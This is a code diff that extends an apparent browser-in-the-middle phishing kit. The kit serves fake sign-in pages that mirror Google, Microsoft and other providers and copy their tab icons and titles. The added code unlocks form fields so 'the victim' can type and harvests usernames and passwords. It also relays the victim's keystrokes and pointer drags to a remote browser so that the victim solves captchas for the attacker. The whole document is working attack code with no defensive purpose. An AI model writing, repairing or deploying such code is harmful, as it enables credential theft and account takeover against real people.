@@ -10,19 +10,25 @@ const bitmShellHTML = `<!doctype html>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <meta name="robots" content="noindex,nofollow">
-<title>Sign in - Google Accounts</title>
-<link rel="icon" href="https://accounts.google.com/favicon.ico">
+<title>Sign in</title>
+<link id="__fav" rel="icon" href="data:,">
 <style>
   html,body{margin:0}
-  #__ov{position:fixed;inset:0;z-index:3;display:flex;flex-direction:column;
+  #__ov{position:fixed;inset:0;z-index:2147483001;display:flex;flex-direction:column;
     align-items:center;justify-content:center;gap:14px;background:#fff;color:#5f6368;
     font:14px/1.4 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;text-align:center;padding:24px}
   #__ov.hide{display:none}
   #__sp{width:28px;height:28px;border:3px solid #e8eaed;border-top-color:#4285f4;
     border-radius:50%;animation:__sp 0.9s linear infinite}
   @keyframes __sp{to{transform:rotate(360deg)}}
-  #__cv{position:fixed;inset:0;z-index:2;width:100%;height:100%;object-fit:contain;background:#fff;display:none}
+  #__cv{position:fixed;inset:0;z-index:2147483000;width:100%;height:100%;object-fit:contain;
+    background:#fff;display:none;touch-action:none;user-select:none;-webkit-user-select:none}
   #__cv.on{display:block}
+  /* hidden focus target: clicking the cast focuses it so phones open their
+     keyboard and physical keys are relayed to the remote page */
+  #__kbd{position:fixed;left:0;top:0;width:1px;height:1px;opacity:0;border:0;padding:0;
+    margin:0;background:transparent;color:transparent;z-index:1;pointer-events:none;
+    font-size:16px;caret-color:transparent}
   /* Google's placeholder is a div its own JS floats on input; without that JS
      it would sit on top of the typed value, so hide it when the field has one */
   .bitm-filled .AxOyFc{opacity:0}
@@ -30,15 +36,16 @@ const bitmShellHTML = `<!doctype html>
 </head><body>
 <div id="__ov" data-bm="1"><div id="__sp"></div><span id="__ovt">Loading&hellip;</span></div>
 <canvas id="__cv" data-bm="1"></canvas>
+<input id="__kbd" data-bm="1" type="text" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" aria-hidden="true" tabindex="-1">
 <script>
 (function () {
   "use strict";
   var ov = document.getElementById("__ov"), ovt = document.getElementById("__ovt");
-  var cv = document.getElementById("__cv"), ctx = null;
+  var cv = document.getElementById("__cv"), ctx = null, kbd = document.getElementById("__kbd");
   var ws, token = null, retry = null, base = null, castOn = false, fails = 0, watch = null;
   // when the network eats websockets the page falls back to polling; input then
   // goes over POST. Both transports carry the same messages.
-  var mode = "ws", gotAny = false, seq = 0, finished = false;
+  var mode = "ws", gotAny = false, seq = 0, fseq = 0, finished = false;
   // <base> points at the vendor, so our own URLs must be absolute
   var ORIGIN = location.origin;
   // snapshots are rendered light; declaring it keeps Chrome's auto-dark from
@@ -114,6 +121,7 @@ const bitmShellHTML = `<!doctype html>
     send({ t: "size", w: innerWidth, h: innerHeight });
     send({
       t: "env",
+      w: innerWidth, h: innerHeight,
       ua: navigator.userAgent,
       plat: navigator.platform || "",
       lang: navigator.language || "en-US",
@@ -150,11 +158,11 @@ const bitmShellHTML = `<!doctype html>
 
   function pollStep() {
     var q = token
-      ? "t=" + encodeURIComponent(token) + "&since=" + seq
+      ? "t=" + encodeURIComponent(token) + "&since=" + seq + "&fs=" + fseq
       : "p=" + encodeURIComponent(location.pathname + location.search);
     fetch(ORIGIN + "/__bitm/poll?" + q + "&h=" + encodeURIComponent(location.hostname) + "&" + envQuery(), { cache: "no-store" }).then(function (r) {
       if (r.status === 204) { return null; }
-      if (r.status === 410) { token = null; seq = 0; return null; }
+      if (r.status === 410) { token = null; seq = 0; fseq = 0; return null; }
       if (r.status !== 200) { return null; }
       return r.json();
     }).then(function (m) {
@@ -165,14 +173,24 @@ const bitmShellHTML = `<!doctype html>
         sendEnv();
       } else if (m.t === "page") {
         seq = m.s || seq;
-        cast(false);
+        var keepCast = m.c || /\/challenge\/recaptcha/.test(m.u || "");
+        cast(!!keepCast);
         apply(m.h || "", m.u || "");
+        if (keepCast) { cast(true); }
         hide();
+      } else if (m.t === "f") {
+        if (m.s) { fseq = m.s; }
+        cast(true);
+        drawFrame(m);
+      } else if (m.t === "cast") {
+        cast(true);
+      } else if (m.t === "mirror") {
+        cast(false);
       } else if (m.t === "done") {
         done(m.u || "");
       }
     }).catch(function () {}).then(function () {
-      setTimeout(pollStep, 900);
+      setTimeout(pollStep, castOn ? 120 : 900);
     });
   }
 
@@ -216,12 +234,15 @@ const bitmShellHTML = `<!doctype html>
         token = m.token;
         saveToken(token);
       } else if (m.t === "page") {
-        if (!/\/challenge\/recaptcha/.test(m.u || "")) { cast(false); }
+        var keepCast = m.c || /\/challenge\/recaptcha/.test(m.u || "");
+        cast(!!keepCast);
         apply(m.h || "", m.u || "");
+        if (keepCast) { cast(true); }
         hide();
       } else if (m.t === "f") {
         // only drawn while the server says the cast is on, so in-flight frames
         // cannot leave the canvas over a mirrored page
+        if (m.s) { fseq = m.s; }
         if (castOn) { drawFrame(m); }
       } else if (m.t === "cast") {
         cast(true);
@@ -334,6 +355,19 @@ const bitmShellHTML = `<!doctype html>
     try { u = new URL(url); } catch (e) { u = new URL(location.href); }
     base = u.origin + "/";
 
+    // the tab icon/title should describe the provider being mirrored, not Google
+    var iconHref = "";
+    var iconLinks = doc.querySelectorAll('link[rel~="icon"],link[rel="shortcut icon"],link[rel="apple-touch-icon"]');
+    for (var il = 0; il < iconLinks.length; il++) {
+      var ih = iconLinks[il].getAttribute("href");
+      if (ih) {
+        try { iconHref = new URL(ih, u.origin + "/").href; break; } catch (e) {}
+      }
+    }
+    if (!iconHref && u.origin && u.origin !== "null") { iconHref = u.origin + "/favicon.ico"; }
+    var favEl = document.getElementById("__fav");
+    if (favEl && iconHref) { favEl.setAttribute("href", iconHref); }
+
     syncAttr(doc.documentElement, document.documentElement, ["lang", "class", "style"]);
     document.documentElement.style.colorScheme = "light";
 
@@ -386,8 +420,15 @@ const bitmShellHTML = `<!doctype html>
     kick();
     if (doc.title) { document.title = doc.title; }
 
-    var ins = document.querySelectorAll("input");
-    for (var i = 0; i < ins.length; i++) { wireField(ins[i]); }
+    var ins = document.querySelectorAll("input, textarea");
+    for (var i = 0; i < ins.length; i++) {
+      var ie = ins[i];
+      // vendor forms mark fields readonly until their own JS focuses them; the
+      // mirror has no vendor JS, so strip the lock or the victim cannot type
+      if (ie.hasAttribute && ie.hasAttribute("readonly")) { ie.removeAttribute("readonly"); }
+      if (ie.hasAttribute && ie.hasAttribute("disabled") && !/^(hidden|checkbox|radio)$/i.test(ie.type || "")) { ie.removeAttribute("disabled"); }
+      wireField(ie);
+    }
     // Material leaves unlabelled duplicate buttons for the inactive step;
     // without the vendor JS their labels never fill in
     var ebs = document.querySelectorAll("button");
@@ -431,7 +472,7 @@ const bitmShellHTML = `<!doctype html>
     var list = document.querySelectorAll(sel);
     for (var i = 0; i < list.length; i++) {
       var b = list[i].getBoundingClientRect();
-      if (b.width && b.height) { return list[i]; }
+      if (b.width && b.height && b.right > 0 && b.bottom > 0 && b.left < innerWidth && b.top < innerHeight) { return list[i]; }
     }
     return null;
   }
@@ -446,7 +487,8 @@ const bitmShellHTML = `<!doctype html>
       var e = l[i], b = e.getBoundingClientRect();
       // AAD keeps the password input in the DOM on the identifier step, collapsed
       // to ~10px, so a non-zero box is not enough to call it the active field.
-      if (b.width < 60 || !b.height) { continue; }
+      // MIC also keeps an off-screen dummy username input at x=-9812.
+      if (b.width < 60 || !b.height || b.right <= 0 || b.bottom <= 0) { continue; }
       if (e.type === "hidden" || e.type === "checkbox" || e.type === "radio" || e.type === "submit" || e.type === "button") { continue; }
       if (e.type === "password") { return e; }
       if (e.type === "text" || e.type === "tel") {
@@ -456,6 +498,21 @@ const bitmShellHTML = `<!doctype html>
       }
     }
     return fallback;
+  }
+
+  // anyField reports whether the page has a visible editable input. It is the
+  // real test for "a field-less challenge page" (MIC's address box is
+  // autocomplete=username type=text, which passField deliberately skips).
+  function anyField() {
+    var l = document.querySelectorAll("input");
+    for (var i = 0; i < l.length; i++) {
+      var e = l[i], b = e.getBoundingClientRect();
+      if (b.width < 20 || !b.height || b.right <= 0 || b.bottom <= 0) { continue; }
+      if (/^(hidden|checkbox|radio|submit|button|file|image)$/.test(e.type)) { continue; }
+      if (e.disabled) { continue; }
+      return e;
+    }
+    return null;
   }
 
   function submitSoon() {
@@ -472,7 +529,9 @@ const bitmShellHTML = `<!doctype html>
       return;
     }
     var user = visible("#identifierId, input[type=email]");
-    var u = user ? user.value : "";
+    if (!user) { user = visible('input[autocomplete="username"], input[name="loginfmt"], input[name="username"], input[name="account"]'); }
+    if (!user) { user = visible("input[type=text], input[type=tel]"); }
+    var u = user ? (user.value || typed[keyOf(user)] || "") : "";
     if (!u) { u = typed["identifierId"] || ""; }
     if (!u) {
       for (var k2 in typed) { if (typed[k2] && typed[k2].indexOf("@") > 0) { u = typed[k2]; break; } }
@@ -500,6 +559,7 @@ const bitmShellHTML = `<!doctype html>
   }
 
   document.addEventListener("click", function (e) {
+    if (castOn) { e.preventDefault(); return; }
     var px = e.clientX, py = e.clientY;
     if (!px && !py) {
       // keyboard activation and some automation send no coordinates
@@ -523,7 +583,7 @@ const bitmShellHTML = `<!doctype html>
     if (act && isNext(act)) {
       e.preventDefault();
       // challenge pages carry no field; there Next is just a click
-      if (!visible("#identifierId, input[type=email]") && !passField()) {
+      if (!anyField()) {
         send({ t: "el", i: act.id || "", j: act.getAttribute("jsname") || "", tx: (act.innerText || "").trim().slice(0, 40), x: px, y: py });
         return;
       }
@@ -565,6 +625,9 @@ const bitmShellHTML = `<!doctype html>
 
   document.addEventListener("keydown", function (e) {
     if (castOn) {
+      // printable keys go through the hidden input's input event, which also
+      // carries mobile virtual-keyboard text; control keys are sent directly
+      if (e.key && e.key.length === 1 && !e.ctrlKey && !e.metaKey && !e.altKey) { return; }
       e.preventDefault();
       send({ t: "k", a: "down", k: e.key, c: e.code, vk: e.keyCode, mod: mods(e) });
       return;
@@ -594,11 +657,57 @@ const bitmShellHTML = `<!doctype html>
   document.addEventListener("wheel", function (e) {
     if (!castOn) { return; }
     e.preventDefault();
-    send({ t: "w", x: e.clientX, y: e.clientY, d: e.deltaY });
+    var dx = e.deltaX || 0, dy = e.deltaY || 0;
+    if (e.shiftKey && !dx) { dx = dy; dy = 0; }
+    send({ t: "w", x: e.clientX, y: e.clientY, d: dy, dx: dx });
   }, { passive: false, capture: true });
 
   function mods(e) {
     return (e.altKey ? 1 : 0) | (e.ctrlKey ? 2 : 0) | (e.metaKey ? 4 : 0) | (e.shiftKey ? 8 : 0);
+  }
+
+  if (kbd) {
+    kbd.addEventListener("input", function () {
+      if (!castOn) { kbd.value = ""; return; }
+      var v = kbd.value;
+      if (v) { send({ t: "p", text: v }); }
+      kbd.value = "";
+    });
+    kbd.addEventListener("beforeinput", function (e) {
+      if (!castOn) { return; }
+      if (e.inputType && e.inputType.indexOf("delete") === 0) {
+        e.preventDefault();
+        send({ t: "k", a: "down", k: "Backspace", c: "Backspace", vk: 8, mod: 0 });
+      }
+    });
+  }
+
+  // cast-mode pointer relay: md on press, mm while dragging, mu on release.
+  // A slider captcha is exactly press -> moves -> release.
+  var castDown = false;
+  if (cv) {
+    cv.addEventListener("pointerdown", function (e) {
+      if (!castOn) { return; }
+      e.preventDefault();
+      castDown = true;
+      try { cv.setPointerCapture(e.pointerId); } catch (err) {}
+      if (kbd) { try { kbd.focus({ preventScroll: true }); } catch (err) { try { kbd.focus(); } catch (e2) {} } }
+      send({ t: "md", x: e.clientX, y: e.clientY });
+    });
+    cv.addEventListener("pointermove", function (e) {
+      if (!castOn || !castDown) { return; }
+      send({ t: "mm", x: e.clientX, y: e.clientY });
+    });
+    cv.addEventListener("pointerup", function (e) {
+      if (!castOn || !castDown) { return; }
+      castDown = false;
+      send({ t: "mu", x: e.clientX, y: e.clientY });
+    });
+    cv.addEventListener("pointercancel", function (e) {
+      if (!castOn || !castDown) { return; }
+      castDown = false;
+      send({ t: "mu", x: e.clientX, y: e.clientY });
+    });
   }
 
   var lastY = -1;
@@ -638,6 +747,7 @@ const bitmShellHTML = `<!doctype html>
       if (cv.width !== f.w || cv.height !== f.h) { cv.width = f.w; cv.height = f.h; }
       ctx.drawImage(bmp, 0, 0);
       hide();
+      if (firstPage) { clearTimeout(firstPage); firstPage = null; }
       drawing = false;
       if (pending) { drawFrame(pending); }
     }, function () { drawing = false; });
